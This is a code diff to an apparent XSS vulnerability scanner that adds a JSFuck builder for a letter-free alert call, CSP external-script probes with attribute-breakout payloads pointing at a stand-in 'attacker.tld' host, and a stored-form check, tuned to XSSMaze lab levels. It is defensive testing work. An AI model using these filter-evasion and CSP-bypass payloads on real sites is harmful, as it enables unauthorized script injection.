@@ -198,6 +198,60 @@ def _set_json_leaf(obj, path: str, value) -> None:
     cur[tokens[-1]] = value
 
 
+# Phase 268: letters-free JavaScript (JSFuck) call to alert(<numeric token>).
+# XSSMaze jf-xss-level1 strips every ASCII letter from the query before
+# reflecting it as a bare script statement, so the payload must be built from
+# []()!+ only.  The token is a bare numeric literal (outside any string), so
+# verify_semantic can locate the executed call without letters in the payload.
+def _build_letter_free_alert_call() -> str:
+    false_s = "(![]+[])"          # "false"
+    true_s = "(!![]+[])"          # "true"
+    undef_s = "([][[]]+[])"       # "undefined"
+
+    def _num(n: int) -> str:
+        if n == 0:
+            return "+[]"
+        return "+!![]" + "+!![]" * (n - 1)
+
+    def _ch(expr: str, idx: int) -> str:
+        return f"({expr})[{_num(idx)}]"
+
+    def _cat(parts) -> str:
+        return "(" + "+".join(parts) + ")"
+
+    # "filter" from false/true/undefined character indices.
+    filter_s = _cat([
+        _ch(false_s, 0), _ch(undef_s, 5), _ch(false_s, 2),
+        _ch(true_s, 0), _ch(false_s, 4), _ch(true_s, 1),
+    ])
+    filter_prop = f"[][{filter_s}]"       # Array.prototype.filter
+    filter_src = f"({filter_prop}+[])"    # function source string
+    # "constructor" from the function source + false/true character indices.
+    ctor_s = _cat([
+        _ch(filter_src, 3), _ch(filter_src, 6), _ch(filter_src, 2),
+        _ch(false_s, 3), _ch(true_s, 0), _ch(true_s, 1),
+        _ch(true_s, 2), _ch(filter_src, 3), _ch(true_s, 0),
+        _ch(filter_src, 6), _ch(true_s, 1),
+    ])
+    func_ctor = f"{filter_prop}[{ctor_s}]"   # Function constructor
+    # "return alert" assembled from the same built-in strings.
+    ret_alert = _cat([
+        _ch(true_s, 1), _ch(false_s, 4), _ch(true_s, 0),
+        _ch(true_s, 2), _ch(true_s, 1), _ch(undef_s, 1),
+        _ch(filter_src, 8), _ch(false_s, 1), _ch(false_s, 2),
+        _ch(false_s, 4), _ch(true_s, 1), _ch(true_s, 0),
+    ])
+    return f"{func_ctor}({ret_alert})()"
+
+
+_JSF_ALERT_CALL = _build_letter_free_alert_call()
+
+
+def _letter_free_alert_js(num_token: str) -> str:
+    """Return ``alert(<num_token>)`` in letter-free JSFuck syntax."""
+    return f"{_JSF_ALERT_CALL}({num_token})"
+
+
 class Scanner(StoredBlindMixin, AdvancedLayerMixin, CrawlMixin):
     def __init__(self, requester: Requester | None = None,
                  use_headless: bool = False, max_transforms: int = 12,
@@ -459,6 +513,7 @@ class Scanner(StoredBlindMixin, AdvancedLayerMixin, CrawlMixin):
         # not already covered.  Skipped when --crawl already ran, and the
         # helper refuses destructive / credential / file-upload forms.
         json_endpoints = []
+        same_page_forms = []
         if (not self.crawl and str(method).upper() == "GET"):
             try:
                 existing_keys = set()
@@ -481,6 +536,7 @@ class Scanner(StoredBlindMixin, AdvancedLayerMixin, CrawlMixin):
                         continue
                     existing_keys.add(key)
                     endpoints.append((f_url, f_method, f_params, f_data))
+                    same_page_forms.append(form_ep)
             except Exception as e:
                 _log.warning("same-page form discovery error: %s", e,
                              exc_info=self.verbose)
@@ -552,6 +608,15 @@ class Scanner(StoredBlindMixin, AdvancedLayerMixin, CrawlMixin):
                     _log.warning("[!] JSON endpoint scan stopped early (%s)",
                                  e)
                     break
+        # Phase 268: form POSTs may create session/server state that the entry
+        # page renders on the next GET (stored preview).  Bounded roundtrip on
+        # a private session clone; finding lands on the viewer page_url.
+        if same_page_forms:
+            try:
+                self._try_same_page_form_stored(url, params, same_page_forms)
+            except Exception as e:
+                _log.warning("same-page stored form check error: %s", e,
+                             exc_info=self.verbose)
         if self.oob and oob_collect:
             self.collect_oob()
         if self._progress:
@@ -950,6 +1015,13 @@ class Scanner(StoredBlindMixin, AdvancedLayerMixin, CrawlMixin):
                                     url, param, in_body=is_body,
                                     method=method, confirmed=True)
                                 self.coverage.record_finding(url, method)
+                if not _encoded_ok:
+                    if self._try_letter_stripped_js(
+                            req, url, method, params, data, param, is_body):
+                        self.coverage.record_param(
+                            url, param, in_body=is_body,
+                            method=method, confirmed=True)
+                        self.coverage.record_finding(url, method)
                 return  # not reflected -> skip
         else:
             reflected_marker = marker
@@ -1193,11 +1265,16 @@ class Scanner(StoredBlindMixin, AdvancedLayerMixin, CrawlMixin):
             if _ev_in_tag:
                 confirmed = self._try_event_attr_fallbacks(
                     req, url, method, params, data, param, is_body, context)
-        # Phase 267: filter-shape fallbacks learned from the 2026-12-25 real
-        # XSSMaze run (29 misses -> bounded payload shapes for case filters,
-        # quote/paren stripping, bare comment/iframe/attr contexts, entity
-        # handlers, prefix-window filters and wildcard-CSP external scripts).
-        if not confirmed and csp_hdr and context == "html_element":
+        # Phase 267/268: CSP external-script inclusion.  Wildcard CSP allows
+        # ``<script src=//attacker/...>``; ``script-src 'self'`` allows a
+        # same-origin/relative script URL (XSSMaze nonce-level3 needs an
+        # attribute breakout first).  Verifier allowlists the src against
+        # every enforcing CSP, using the response URL for relative/'self'.
+        _csp_ext_ctxs = (
+            "html_element", "url_href", "html_attribute_dq",
+            "html_attribute_sq", "html_attribute_noquote", "meta_refresh",
+        )
+        if not confirmed and csp_hdr and context in _csp_ext_ctxs:
             confirmed = self._try_csp_external_script(
                 req, url, method, params, data, param, is_body, context)
         if not confirmed and not marker_escaped and not csp_strict:
@@ -2101,36 +2178,65 @@ class Scanner(StoredBlindMixin, AdvancedLayerMixin, CrawlMixin):
 
     def _try_csp_external_script(self, req, url, method, params, data, param,
                                  is_body, context):
-        """Phase 267: wildcard-CSP external script inclusion.
+        """Phase 267/268: CSP external-script inclusion.
 
-        ``script-src *`` blocks inline script/attr execution but allows a
-        network script source.  Injecting ``<script src=//attacker/x.js>``
-        is the working vector; verifier's ``external_script`` verdict
-        requires the host to be explicitly allowed by every enforcing CSP.
+        ``script-src *`` allows ``<script src=//attacker/x.js>``; Phase 268
+        adds ``script-src 'self'`` (XSSMaze nonce-level3), where the payload
+        must break out of a quoted attribute and load a same-origin script
+        URL.  ``verifier._external_script_allowed`` require the URL to be
+        allowed by every enforcing CSP; relative src values are resolved
+        against ``url`` for the ``'self'`` comparison.  The finding states
+        the static CSP allowance -- whether a usable same-origin JS gadget /
+        upload exists is a separate exploitation step, not claimed here.
         """
         token = "xssv_" + secrets.token_hex(4)
-        variant = f"<script src=//attacker.tld/{token}.js></script>"
-        probe = self._set_param(params, data, param, variant, is_body)
-        try:
-            resp = req.request(method, url, params=probe["params"],
-                               data=probe["data"])
-            self._bump()
-            self.coverage.record_request(url, method)
-        except Exception:
-            return False
-        resp_text = resp.text or ""
-        if token not in resp_text:
-            return False
-        v = verifier.verify_semantic(
-            resp_text, token, response_headers=dict(resp.headers))
-        if not v.get("confirmed") or v.get("context") != "external_script":
-            return False
-        if not verifier.payload_survived(resp_text, variant):
-            return False
-        self._record(req, url, method, param, is_body, "reflected",
-                     context, variant, ["csp_external_script"], v, resp,
-                     token)
-        return True
+        if context == "html_element":
+            variants = (
+                ("csp_external_script_wildcard",
+                 f"<script src=//attacker.tld/{token}.js></script>"),
+                ("csp_self_external_script",
+                 f"<script src=/{token}.js></script>"),
+            )
+        else:
+            variants = (
+                ("csp_self_attr_dq_breakout",
+                 f'"><script src="/{token}.js"></script>'),
+                ("csp_self_attr_sq_breakout",
+                 f"'><script src='/{token}.js'></script>"),
+                ("csp_wildcard_attr_dq_breakout",
+                 f'"><script src=//attacker.tld/{token}.js></script>'),
+                ("csp_wildcard_attr_sq_breakout",
+                 f"'><script src=//attacker.tld/{token}.js></script>"),
+            )
+        for label, variant in variants:
+            self._check_cancel()
+            probe = self._set_param(params, data, param, variant, is_body)
+            try:
+                resp = req.request(method, url, params=probe["params"],
+                                   data=probe["data"])
+                self._bump()
+                self.coverage.record_request(url, method)
+            except Exception:
+                continue
+            resp_text = resp.text or ""
+            if token not in resp_text:
+                continue
+            v = verifier.verify_semantic(
+                resp_text, token, response_headers=dict(resp.headers),
+                response_url=url)
+            if (not v.get("confirmed")
+                    or v.get("context") != "external_script"):
+                continue
+            if not verifier.payload_survived(resp_text, variant):
+                continue
+            self.coverage.touch_layer(
+                url, "L1_csp_external_script", method,
+                detail=f"param='{param}' {label}")
+            self._record(req, url, method, param, is_body, "reflected",
+                         "external_script", variant, [label], v, resp,
+                         token)
+            return True
+        return False
 
     def _try_prefix_window_payload(self, req, url, method, params, data,
                                    param, is_body, context):
@@ -2158,6 +2264,69 @@ class Scanner(StoredBlindMixin, AdvancedLayerMixin, CrawlMixin):
         self._record(req, url, method, param, is_body, "reflected",
                      context, variant, ["digit_prefix_window"], v, resp,
                      token)
+        return True
+
+    def _try_letter_stripped_js(self, req, url, method, params, data, param,
+                                is_body):
+        """Phase 268: ASCII-letter stripping before a bare <script> echo.
+
+        The plain marker loses its letters, so the normal reflection gate
+        never runs.  Probe with a digit-only token first (letters cannot
+        survive the filter, digits can); if that lands inside script_block,
+        send a letter-free JSFuck payload that calls
+        ``alert(<same numeric token>)`` and verify structurally.  Using a
+        dedicated digit probe avoids depending on how many digits happened to
+        be in the random alphanumeric marker (the 2026-12-26 full run hit the
+        ~2% low-digit case and missed jf-xss-level1).
+        """
+        token = str(secrets.randbelow(900000000) + 100000000)
+        self.coverage.record_param(url, param, in_body=is_body,
+                                   method=method, payload_class="script_block",
+                                   payloads_sent=1)
+        probe = self._set_param(params, data, param, token, is_body)
+        try:
+            presp = req.request(method, url, params=probe["params"],
+                                data=probe["data"])
+            self._bump()
+            self.coverage.record_request(url, method)
+        except Exception:
+            return False
+        probe_text = presp.text or ""
+        if token not in probe_text:
+            return False
+        try:
+            sel = ctx.analyze_all(probe_text, token)
+        except Exception:
+            return False
+        if sel.get("context") != "script_block":
+            return False
+        self.coverage.touch_layer(
+            url, "L1_reflected", method,
+            detail=f"param='{param}' letter-stripped JSFuck fallback")
+        variant = _letter_free_alert_js(token)
+        self.coverage.record_param(url, param, in_body=is_body,
+                                   method=method, payload_class="script_block",
+                                   payloads_sent=1)
+        probe = self._set_param(params, data, param, variant, is_body)
+        try:
+            resp = req.request(method, url, params=probe["params"],
+                               data=probe["data"])
+            self._bump()
+            self.coverage.record_request(url, method)
+        except Exception:
+            return False
+        resp_text = resp.text or ""
+        if token not in resp_text:
+            return False
+        v = verifier.verify_semantic(
+            resp_text, token, response_headers=dict(resp.headers))
+        if not v.get("confirmed"):
+            return False
+        if not verifier.payload_survived(resp_text, variant):
+            return False
+        self._record(req, url, method, param, is_body, "reflected",
+                     v.get("context") or "script_block", variant,
+                     ["letter_stripped_jsfuck"], v, resp, token)
         return True
 
     def _try_hpp_first_wins(self, req, url, method, params, data, param,
